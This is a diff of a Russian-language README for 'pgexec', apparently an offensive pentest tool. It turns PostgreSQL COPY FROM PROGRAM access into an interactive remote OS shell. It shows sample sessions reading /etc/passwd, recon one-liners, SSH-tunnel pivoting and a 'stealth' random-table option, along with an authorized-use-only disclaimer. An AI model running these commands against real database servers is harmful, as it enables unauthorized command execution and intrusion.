@@ -1,13 +1,16 @@
 # pgexec — терминал через PostgreSQL `COPY ... FROM PROGRAM`
 
-Запустил **один раз** — работаешь как в обычном терминале на узле, где крутится
-PostgreSQL, даже если до самого узла **нет прямого сетевого доступа** и
-reverse-shell поднять не получается. Единственное условие — есть рабочее
-подключение к БД (напрямую или через пивот/SSH-туннель).
+Запустил один раз — получил коннект и работаешь **как по SSH**:
 
-Команда выполняется на сервере БД от ОС-пользователя, под которым работает
-PostgreSQL (обычно `postgres`), а stdout/stderr читается обратно **по тому же
-соединению** — обратный канал не нужен.
+```bash
+./pgexec.py -h 10.10.10.5 -U postgres -W
+```
+
+Дальше обычные команды ОС. Выход: **`exit`** или **Ctrl+D**.
+
+Работает даже когда до узла нет прямого сетевого доступа и reverse-shell не
+поднять: команда выполняется на сервере БД от ОС-пользователя PostgreSQL
+(обычно `postgres`), а вывод читается обратно по тому же соединению.
 
 > ⚠️ Использовать **только** с письменным разрешением на тестируемую
 > инфраструктуру / в CTF. Автор не несёт ответственности за неправомерное
@@ -15,18 +18,32 @@ PostgreSQL (обычно `postgres`), а stdout/stderr читается обра
 
 ---
 
-## Возможности
+## Как это выглядит
 
-- **Интерактивный терминал**: один запуск → постоянный цикл команд.
-- **Профили подключения**: сохранил один раз — дальше просто `./pgexec.py corp`.
-- **Состояние терминала**: `cd`, `pwd`, `export`, `unset` сохраняются между
-  командами (эмулируется через префиксы `cd ... && export ...`).
-- **Локальные команды**: `!ls` выполняет команду на своей машине (Kali).
-- **История команд** через readline (`~/.config/pgexec/history`).
-- **One-shot** режим для скриптов: `-c 'id; uname -a'`.
-- `--check` — проверка права `COPY FROM PROGRAM`.
-- `--random-table` — случайное имя временной таблицы (стелс).
-- `--timeout` / `timeout <сек>` — защита от зависших команд.
+```text
+$ ./pgexec.py -h 10.10.10.5 -U postgres -W
+Password:
+============================================================
+pgexec v2.1.0 — терминал через PostgreSQL COPY FROM PROGRAM
+  host: 10.10.10.5:5432  db: postgres  user: postgres
+  table: cmd_exec
+  выход: exit / Ctrl+D
+============================================================
+postgres@10.10.10.5:/var/lib/postgresql$ id; whoami
+uid=26(postgres) gid=26(postgres) groups=26(postgres)
+postgres
+postgres@10.10.10.5:/var/lib/postgresql$ cd /tmp
+postgres@10.10.10.5:/tmp$ pwd
+/tmp
+postgres@10.10.10.5:/tmp$ ls -la
+...
+postgres@10.10.10.5:/tmp$ cat /etc/passwd | head -3
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+postgres@10.10.10.5:/tmp$ !ls -la       # локально на Kali
+postgres@10.10.10.5:/tmp$ exit
+```
 
 ---
 
@@ -65,72 +82,37 @@ chmod +x pgexec.py
 
 ---
 
-## Быстрый старт
+## Использование
 
-### 1. Сохрани профиль (один раз)
-
-```bash
-./pgexec.py --save-profile corp -H 10.10.10.5 -U postgres -W
-# или сразу сделать профилем по умолчанию:
-./pgexec.py --save-profile default -H 10.10.10.5 -U postgres -W
-```
-
-Пароль можно передать так: `-W 'secret'` (сохранится в `~/.config/pgexec/config.json`,
-права `0600`), либо просто `-W` — спросит интерактивно. Также работают
-`PGPASSWORD` и `~/.pgpass`.
-
-### 2. Запусти терминал
+### Интерактивный терминал (по умолчанию)
 
 ```bash
-./pgexec.py corp          # по имени профиля
-./pgexec.py               # по профилю default (если задан)
-./pgexec.py 'postgresql://u:p@10.10.10.5:5432/postgres'
-./pgexec.py -H 10.10.10.5 -U postgres -W
+./pgexec.py -h 10.10.10.5 -U postgres -W
 ```
 
-Дальше работаешь как в терминале:
+- `-W` без значения — спросит пароль интерактивно.
+- `-W 'secret'` — передать пароль сразу.
+- Работают также `PGPASSWORD` и `~/.pgpass`.
 
-```text
-postgres@10.10.10.5:/var/lib/postgresql$ id; whoami
-uid=26(postgres) gid=26(postgres) groups=26(postgres)
-postgres
-postgres@10.10.10.5:/var/lib/postgresql$ cd /tmp
-postgres@10.10.10.5:/tmp$ pwd
-/tmp
-postgres@10.10.10.5:/tmp$ ls -la
-...
-postgres@10.10.10.5:/tmp$ cat /etc/passwd | head -3
-root:x:0:0:root:/root:/bin/bash
-daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
-bin:x:2:2:bin:/bin:/usr/sbin/nologin
-postgres@10.10.10.5:/tmp$ !ls -la      # локально на Kali
-```
-
-### 3. Одна команда (для скриптов)
+### Одна команда (для скриптов)
 
 ```bash
-./pgexec.py corp -c 'hostname; ip a; ss -lntp'
-./pgexec.py -H 10.10.10.5 -U postgres -W -c 'cat /etc/passwd'
+./pgexec.py -h 10.10.10.5 -U postgres -W -c 'hostname; ip a; ss -lntp'
+./pgexec.py 'postgresql://u:p@10.10.10.5:5432/postgres' -c 'cat /etc/passwd'
 ```
 
-### 4. Проверка
+### Проверка
 
 ```bash
-./pgexec.py corp --check
+./pgexec.py -h 10.10.10.5 -U postgres -W --check
 ```
 
----
-
-## Управление профилями
+### Через SSH-туннель (пивот)
 
 ```bash
-./pgexec.py --list-profiles              # показать профили
-./pgexec.py --save-profile prod -H 10.0.0.2 -U postgres -W
-./pgexec.py --set-default prod           # prod — профиль по умолчанию
-./pgexec.py --delete-profile prod
+ssh -L 5432:127.0.0.1:5432 user@pivot -N &
+./pgexec.py -h 127.0.0.1 -U postgres -W
 ```
-
-Профили хранятся в `~/.config/pgexec/config.json` (права `0600`).
 
 ---
 
@@ -150,7 +132,7 @@ postgres@10.10.10.5:/tmp$ !ls -la      # локально на Kali
 | `table <имя>` | Сменить имя временной таблицы |
 | `stderr on\|off` | Подмешивать stderr к выводу (по умолчанию `on`) |
 | `help`, `?` | Справка |
-| `exit`, `quit`, `\q` | Выход |
+| `exit`, `quit`, `\q`, **Ctrl+D** | Выход |
 
 Всё остальное — команда ОС, выполняется на удалённом узле.
 
@@ -160,8 +142,8 @@ postgres@10.10.10.5:/tmp$ !ls -la      # локально на Kali
 
 | Опция | Назначение |
 |-------|------------|
-| `target` | Имя профиля или DSN `postgresql://...` |
-| `-H, --host` | Хост PostgreSQL |
+| `dsn` | Строка подключения `postgresql://...` |
+| `-h, --host` | Хост PostgreSQL |
 | `-p, --port` | Порт (по умолчанию `5432`) |
 | `-U, --user` | Пользователь БД |
 | `-W, --password` | Пароль; без значения — спросить |
@@ -170,15 +152,14 @@ postgres@10.10.10.5:/tmp$ !ls -la      # локально на Kali
 | `--connect-timeout` | Таймаут подключения, сек (по умолчанию `10`) |
 | `-c, --command` | Одна команда и выход |
 | `-t, --table` | Имя временной таблицы (по умолчанию `cmd_exec`) |
-| `--random-table` | Случайное имя таблицы |
+| `--random-table` | Случайное имя таблицы (стелс) |
 | `--timeout` | Обернуть команду в GNU `timeout <сек>` |
 | `--stderr-separate` | Не подмешивать stderr |
 | `--check` | Проверить подключение и право, затем выйти |
-| `--save-profile [NAME]` | Сохранить профиль (по умолчанию `default`) |
-| `--delete-profile NAME` | Удалить профиль |
-| `--set-default NAME` | Сделать профиль используемым по умолчанию |
-| `--list-profiles` | Показать профили |
 | `--no-banner` / `--no-color` | Отключить баннер / цвета |
+| `--help` | Справка |
+
+Флаги совпадают с `psql`: `-h`, `-p`, `-U`, `-W`, `-d`.
 
 ---
 
@@ -210,25 +191,6 @@ postgres@10.10.10.5:/tmp$ !ls -la      # локально на Kali
 - Пустой вывод команды показывается как `(пустой вывод)`.
 - Длинные/интерактивные команды могут блокировать соединение — используйте
   `--timeout` / `timeout <сек>`.
-
----
-
-## Примеры под разные кейсы
-
-```bash
-# сбор фактов
-./pgexec.py corp -c 'hostname; ip a; ss -lntp'
-
-# чтение файлов, доступных пользователю postgres
-./pgexec.py corp -c 'cat /etc/passwd'
-
-# запись файла (если права позволяют)
-./pgexec.py corp -c 'echo test > /tmp/pwned.txt'
-
-# через SSH-туннель (пивот)
-ssh -L 5432:127.0.0.1:5432 user@pivot -N &
-./pgexec.py -H 127.0.0.1 -U postgres -W
-```
 
 ---
 
